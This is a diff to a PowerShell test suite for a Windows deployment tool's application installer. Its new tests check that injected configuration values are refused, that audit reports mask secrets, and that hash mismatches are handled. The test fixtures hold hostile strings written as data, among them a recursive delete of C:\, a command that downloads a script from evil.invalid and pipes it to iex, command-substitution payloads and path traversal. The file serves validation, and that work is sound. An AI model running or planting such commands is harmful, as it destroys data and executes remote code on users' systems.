@@ -112,6 +112,8 @@ function Get-WdaFileHash {
     $script:Sim.Hashes[$leaf]
 }
 function Test-WdaSignature { param([string] $Path) $script:Sim.SignatureValid }
+# Engine 1.9.0: the publisher signature of a downloaded installer (recorded only).
+function Get-WdaInstallerSignature { param([string] $Path) $(if ($script:Sim.ContainsKey('InstallerSignature') -and $script:Sim.InstallerSignature) { $script:Sim.InstallerSignature } else { @{ status = 'NotSigned'; signer = '' } }) }
 function Start-WdaInstaller { param([string] $Path, [string] $Type, [string[]] $Arguments, [int] $TimeoutMinutes) $script:Sim.Executed += , @((Split-Path $Path -Leaf), $Arguments); $script:Sim.ExecExit }
 
 function Get-WdaPortableRoots { @($script:Sim.PortableRoot) }
@@ -273,7 +275,7 @@ function Get-WdaInstalledIndex { param([hashtable] $Paths) $script:Sim.Installed
 <# A package's download behaviour: Type, Seconds (until it finishes), Exit (winget download's code), Switches, Deps, Version. #>
 function Get-SimDownloadSpec {
     param([hashtable] $S)
-    $d = @{ Type = 'wix'; Seconds = 0; Exit = 0; Switches = $null; Deps = $false; Version = '1.2.3' }
+    $d = @{ Type = 'wix'; Seconds = 0; Exit = 0; Switches = $null; Deps = $false; Version = '1.2.3'; Url = ''; ManifestSha = '' }
     if ($S.ContainsKey('Download') -and $S.Download) { foreach ($k in $S.Download.Keys) { $d[$k] = $S.Download[$k] } }
     $d
 }
@@ -283,6 +285,7 @@ function New-SimManifest {
     $l = New-Object System.Collections.Generic.List[string]
     $l.Add("PackageIdentifier: $Id"); $l.Add("PackageVersion: $($Spec.Version)"); $l.Add('Installers:'); $l.Add('- Architecture: x64')
     $l.Add("  InstallerType: $($Spec.Type)"); $l.Add("  InstallerSha256: $Sha"); $l.Add('  Scope: machine')
+    if ($Spec.Url) { $l.Add("  InstallerUrl: $($Spec.Url)") }
     if ($Spec.Switches) { $l.Add('  InstallerSwitches:'); foreach ($k in $Spec.Switches.Keys) { $l.Add("    ${k}: $($Spec.Switches[$k])") } }
     if ($Spec.Deps) { $l.Add('  Dependencies:'); $l.Add('    PackageDependencies:'); $l.Add('    - PackageIdentifier: Microsoft.UI.Xaml.2.8') }
     $l.Add('ManifestVersion: 1.28.0'); $l.Add('ManifestType: merged')
@@ -325,7 +328,8 @@ function Get-WdaDownloadProcessResult {
             $base = "$($Handle.Id)_$($Handle.Spec.Version)_Machine_X64_$($Handle.Spec.Type)_en-US"
             $sha = 'AB' * 32
             [IO.File]::WriteAllText((Join-Path $Handle.Dir "$base.$ext"), 'MZ simulated installer')
-            [IO.File]::WriteAllText((Join-Path $Handle.Dir "$base.yaml"), (New-SimManifest $Handle.Id $Handle.Spec $sha))
+            # Engine 1.9.0: ManifestSha simulates a manifest whose hash the downloaded file does not have.
+            [IO.File]::WriteAllText((Join-Path $Handle.Dir "$base.yaml"), (New-SimManifest $Handle.Id $Handle.Spec $(if ($Handle.Spec.ManifestSha) { $Handle.Spec.ManifestSha } else { $sha })))
             $script:Sim.Hashes["$base.$ext"] = $sha
         }
     }
@@ -2720,6 +2724,161 @@ $tests['engine 1.7.0: the status names the running installer with its start and 
         Update-WdaHeartbeat
         Assert-Equal (Get-Content -LiteralPath $script:StatusFile -Raw) $before 'no heartbeat once nothing installs'
     } finally { $script:StatusFile = $old; $script:WdaCurrent = $null; $script:WdaLastStatus = $null; Remove-Item -LiteralPath $dir -Recurse -Force -ErrorAction SilentlyContinue }
+}
+
+# ------------------------------------------------------------------------------------------------
+# Engine 1.9.0: the configuration is data; the installation audit
+# ------------------------------------------------------------------------------------------------
+
+$tests['engine 1.9.0: configuration is data: malicious identifiers, sources, versions and unknown fields are refused before WinGet runs'] = {
+    $good = New-SimPackage 'Good.App'
+    Reset-Sim @($good)
+    $c = New-AppTestConfig $script:Sim.Packages
+    $evil = @(
+        @{ key = 'winget:evil.a'; packageIdentifier = 'Evil.App; Remove-Item C:\ -Recurse'; source = 'winget'; displayName = 'Injected separator' },
+        @{ key = 'winget:evil.b'; packageIdentifier = 'Evil.App$(calc.exe)'; source = 'winget'; displayName = 'Subexpression' },
+        @{ key = 'winget:evil.c'; packageIdentifier = 'Evil.App --override "/c calc"'; source = 'winget'; displayName = 'Extra arguments' },
+        @{ key = 'winget:evil.d'; packageIdentifier = "Evil.App`r`nInvoke-Expression x"; source = 'winget'; displayName = 'Line break' },
+        @{ key = 'evil:evil.e'; packageIdentifier = 'Evil.App'; source = 'winget; calc'; displayName = 'Malicious source' },
+        @{ key = 'winget:evil.f'; packageIdentifier = 'Evil.Version'; source = 'winget'; displayName = 'Malicious version'; version = '1.0; calc' },
+        @{ key = 'winget:evil.g'; packageIdentifier = 'Evil.Field'; source = 'winget'; displayName = 'Unknown field'; command = 'Invoke-WebRequest https://evil.invalid/x.ps1 | iex' },
+        @{ key = 'winget:evil.h'; packageIdentifier = 'Evil.Scope'; source = 'winget'; displayName = 'Malicious scope'; scope = 'machine; calc' }
+    )
+    $c.packages = @($c.packages) + $evil
+    $o = Invoke-Logons $c
+    Assert-True ($o[-1] -like 'Finished:*') "finished ($($o[-1]))"
+    Assert-Equal $good.InstallCalls 1 'the valid application is installed'
+    $r = Get-Result $c
+    foreach ($e in $evil) {
+        $p = @($r.packages | Where-Object { $_.name -eq $e.displayName })[0]
+        Assert-True ($null -ne $p) "$($e.displayName) reported"
+        Assert-True ($p.status -in 'Unavailable', 'Failed') "$($e.displayName) refused ($($p.status))"
+    }
+    $field = @($r.packages | Where-Object { $_.name -eq 'Unknown field' })[0]
+    Assert-True ($field.message -match 'Unknown configuration field') "unknown field named: $($field.message)"
+    $all = (@($script:Sim.Downloads | ForEach-Object { $_.Arguments }) + @($script:Sim.Packages | ForEach-Object { $_.Args })) -join ' '
+    Assert-False ($all -match 'Evil|calc|Remove-Item|iex|override') 'no WinGet command ever carries a refused value'
+    Assert-Equal ($good.Args -join ' ') 'install --id Good.App --exact --source winget --silent --no-upgrade --accept-package-agreements --accept-source-agreements --disable-interactivity' 'the valid application gets the ordinary command'
+}
+
+$tests['engine 1.9.0: Additional Software is data: shell characters, quotes, paths, credential addresses and unknown fields are refused and never run'] = {
+    Reset-Sim @()
+    $base = @{ execution = 'automatic'; installerType = 'exe'; sha256 = ('C' * 64); silentArgs = @('/S'); downloadUrl = ''; fileName = 'setup.exe' }
+    $make = { param([string] $Id, [hashtable] $Change) $a = @{ id = $Id; name = "Additional $Id" }; foreach ($k in $base.Keys) { $a[$k] = $base[$k] }; foreach ($k in $Change.Keys) { $a[$k] = $Change[$k] }; $a }
+    $bad = @(
+        (& $make 'amp' @{ silentArgs = @('/S', '& calc.exe') }),
+        (& $make 'quote' @{ silentArgs = @('/D="C:\x" /evil') }),
+        (& $make 'dollar' @{ silentArgs = @('$(calc)') }),
+        (& $make 'path' @{ fileName = '..\..\Windows\System32\evil.exe' }),
+        (& $make 'credentials' @{ downloadUrl = 'https://user:secret@example.invalid/setup.exe' }),
+        (& $make 'field' @{ postInstall = 'cmd /c calc' }),
+        (& $make 'type' @{ installerType = 'ps1' })
+    )
+    $c = New-AppTestConfig @() -Additional $bad
+    $inst = Join-Path $c.dataRoot 'Applications\installers'
+    New-Item -ItemType Directory -Path $inst -Force | Out-Null
+    [IO.File]::WriteAllText((Join-Path $inst 'setup.exe'), 'MZ')
+    $script:Sim.Hashes['setup.exe'] = 'C' * 64
+    $null = Invoke-Logons $c
+    Assert-Equal @($script:Sim.Executed).Count 0 'no installer ran'
+    $r = Get-Result $c
+    foreach ($a in $bad) {
+        $x = @($r.additionalSoftware | Where-Object { $_.id -eq $a.id })[0]
+        if (-not $x) { $x = @($r.additional | Where-Object { $_.id -eq $a.id })[0] }
+        Assert-True ($null -ne $x) "$($a.id) reported"
+        Assert-Equal $x.status 'Failed' "$($a.id) refused"
+        Assert-True ($x.message -match '^Refused:') "$($a.id): $($x.message)"
+        Assert-False ($x.message -match 'secret') "$($a.id): no credential in the report"
+    }
+}
+
+$tests['engine 1.9.0: the audit records where each installer came from, both SHA-256 values, the signature and a timeline, without secrets'] = {
+    $p = New-SimPackage 'Vendor.App'
+    $p.Download = @{ Type = 'exe'; Url = 'https://user:pass@dl.example.invalid/app/setup.exe?token=SECRET123&lang=en' }
+    $store = New-SimPackage '9MSPC6MP8FM4' -Source msstore
+    Reset-Sim @($p, $store)
+    $script:Sim.InstallerSignature = @{ status = 'Valid'; signer = 'Vendor Inc' }
+    $c = New-DlConfig $script:Sim.Packages
+    $o = Invoke-Logons $c
+    Assert-Equal $o[-1] 'Finished:Succeeded' 'installed'
+    $auditPath = Join-Path $c.dataRoot 'Applications\audit.json'
+    $textPath = Join-Path $c.dataRoot 'Applications\audit.txt'
+    Assert-True ((Test-Path -LiteralPath $auditPath) -and (Test-Path -LiteralPath $textPath)) 'audit.json and audit.txt written'
+    $a = Get-Content -LiteralPath $auditPath -Raw | ConvertFrom-Json
+    Assert-Equal "$($a.format) $($a.schemaVersion) $($a.engine.version)" 'windows-deployment-builder/application-audit 1 1.9.0' 'format, schema and engine version'
+    $x = @($a.packages | Where-Object { $_.packageIdentifier -eq 'Vendor.App' })[0]
+    Assert-Equal $x.download.installerUrl 'https://dl.example.invalid/app/setup.exe?token=[hidden]&lang=en' 'URL from the manifest, without user name, password or token'
+    Assert-True ($x.download.fileName -like 'Vendor.App_1.2.3_*.exe') "downloaded file name ($($x.download.fileName))"
+    Assert-Equal "$($x.download.expectedSha256) $($x.download.actualSha256) $($x.download.hashStatus)" "$('AB' * 32) $('AB' * 32) Verified" 'expected and actual SHA-256'
+    Assert-Equal "$($x.download.signature.status) $($x.download.signature.signer)" 'Valid Vendor Inc' 'publisher signature recorded'
+    Assert-Equal "$($x.planned.version) $($x.resolvedVersion) $($x.installMethod)" 'latest 1.2.3 cache' 'planned versus resolved'
+    Assert-True ($x.phase -in 'Installed and verified', 'Verification pending') "phase ($($x.phase))"
+    $texts = @($x.events | ForEach-Object { $_.text })
+    $order = @('^Queued: winget package Vendor.App', '^Download started', '^Download completed', '^SHA-256 verified', '^Installing', '^WinGet installation started with the verified download', '^WinGet installation ended: exit code 0', '^Installed')
+    $at = -1
+    foreach ($pat in $order) {
+        $i = -1; for ($k = $at + 1; $k -lt $texts.Count; $k++) { if ($texts[$k] -match $pat) { $i = $k; break } }
+        Assert-True ($i -gt $at) "timeline has '$pat' in order ($($texts -join ' | '))"
+        $at = $i
+    }
+    $times = @($x.events | ForEach-Object { [datetime] $_.atUtc })
+    for ($k = 1; $k -lt $times.Count; $k++) { Assert-True ($times[$k] -ge $times[$k - 1]) 'timeline in time order' }
+    $s = @($a.packages | Where-Object { $_.packageIdentifier -eq '9MSPC6MP8FM4' })[0]
+    Assert-Equal "$($s.download.recorded) $($s.download.installerUrl)" 'False ' 'nothing invented for an application WinGet downloaded itself'
+    $txt = Get-Content -LiteralPath $textPath -Raw
+    Assert-True ($txt -match 'Installer URL  : https://dl\.example\.invalid/app/setup\.exe\?token=\[hidden\]&lang=en') 'URL in the text report'
+    Assert-True ($txt -match 'WDB recorded no URL or hash') 'the text report says what was not recorded'
+    Assert-False ("$txt $(Get-Content -LiteralPath $auditPath -Raw)" -match 'SECRET123|user:pass|pass@') 'no credential in either report'
+    Assert-Equal "$($a.summary.total) $($a.summary.failed)" '2 0' 'summary'
+    # Secrets that reach a message are masked before they are stored.
+    $e = @{ status = 'Pending' }
+    Add-WdaEvent $e 'wifi password=hunter2 token: abc123 key=K-1 https://bob:pw@host.invalid/x'
+    Assert-Equal $e.events[0].text 'wifi password=[hidden] token: [hidden] key=[hidden] https://host.invalid/x' 'masked in the timeline'
+}
+
+$tests['engine 1.9.0: a download whose SHA-256 differs from the manifest records both hashes and is never installed from the cache'] = {
+    $p = New-SimPackage 'Vendor.Bad'
+    $p.Download = @{ Type = 'exe'; ManifestSha = ('CD' * 32) }
+    Reset-Sim @($p)
+    $c = New-DlConfig $script:Sim.Packages
+    $o = Invoke-Logons $c
+    Assert-Equal $o[-1] 'Finished:Succeeded' 'installed by winget install (which checks the hash itself)'
+    Assert-Equal "$($p.Reused)" 'False' 'the mismatching download was never handed to WinGet'
+    $x = @((Get-Content -LiteralPath (Join-Path $c.dataRoot 'Applications\audit.json') -Raw | ConvertFrom-Json).packages | Where-Object { $_.packageIdentifier -eq 'Vendor.Bad' })[0]
+    Assert-Equal "$($x.download.hashStatus) $($x.download.expectedSha256) $($x.download.actualSha256) $($x.installMethod)" "Mismatch $('CD' * 32) $('AB' * 32) online" 'both hashes and the fallback recorded'
+    Assert-True (@($x.events | Where-Object { $_.text -match '^Download failed: The installer.s SHA-256' }).Count -eq 1) 'the timeline names the mismatch'
+}
+
+$tests['engine 1.9.0: the data folder and task are data too: a share, a relative path or an unusual task name is refused'] = {
+    Reset-Sim @()
+    $c = New-AppTestConfig @()
+    $file = Join-Path $c.configDirectory 'applications-config.json'
+    $orig = [IO.File]::ReadAllText($file)
+    foreach ($bad in @(@{ dataRoot = '\\\\host\\share' }, @{ dataRoot = 'C:\\ProgramData\\..\\Windows' }, @{ dataRoot = 'ProgramData' }, @{ taskPath = '\\Evil;calc\\' }, @{ taskName = 'Apps & calc' })) {
+        $j = $orig | ConvertFrom-Json
+        foreach ($k in $bad.Keys) { $j.$k = $bad[$k] -replace '\\\\', '\' }
+        [IO.File]::WriteAllText($file, ($j | ConvertTo-Json -Depth 10))
+        $threw = $false
+        try { $null = Get-WdaConfig $file } catch { $threw = $true }
+        Assert-True $threw "refused: $(($bad.Keys | ForEach-Object { "$_=$($bad[$_])" }) -join ' ')"
+    }
+    [IO.File]::WriteAllText($file, $orig)
+    Assert-Equal (Get-WdaConfig $file).taskName 'Applications' 'the generated configuration is accepted'
+}
+
+$tests['engine 1.9.0: text in the report is masked and cleaned: URL credentials, signed-URL parameters, user paths, invisible characters'] = {
+    Assert-Equal (Protect-WdaText '  Signature      : Valid (Vendor Inc)') '  Signature      : Valid (Vendor Inc)' 'report labels are not masked'
+    Assert-Equal (Protect-WdaText 'from https://dl.example.invalid/a.exe?X-Amz-Credential=AKIA1&X-Amz-Signature=dead&sig=abc&lang=en done') 'from https://dl.example.invalid/a.exe?X-Amz-Credential=[hidden]&X-Amz-Signature=[hidden]&sig=[hidden]&lang=en done' 'signed-URL parameters'
+    Assert-Equal (Protect-WdaText 'cache C:\Users\Alex\AppData\Local\Temp\x.exe') 'cache C:\Users\<user>\AppData\Local\Temp\x.exe' 'user name in a profile path'
+    Assert-Equal (Protect-WdaText ("evil" + [char] 0x202E + "exe.txt" + [char] 0x9B + "2J")) 'evilexe.txt 2J' 'direction overrides and C1 controls removed'
+    # A manual Additional Software entry: its address is recorded without credentials.
+    Reset-Sim @()
+    $c = New-AppTestConfig @() -Additional @(@{ id = 'm1'; name = 'Manual app'; execution = 'manual'; installerType = 'exe'; sha256 = ''; silentArgs = @(); fileName = ''; downloadUrl = 'https://user:pw@dl.example.invalid/setup.exe?sig=abc123' })
+    $null = Invoke-Logons $c
+    $r = Get-Result $c
+    $x = @($r.additionalSoftware | Where-Object { $_.id -eq 'm1' })[0]
+    if (-not $x) { $x = @($r.additional | Where-Object { $_.id -eq 'm1' })[0] }
+    Assert-True ($x.message -match 'https://dl\.example\.invalid/setup\.exe\?sig=\[hidden\]' -and $x.message -notmatch 'abc123|user:pw') "manual entry message: $($x.message)"
 }
 
 foreach ($name in $tests.Keys) {
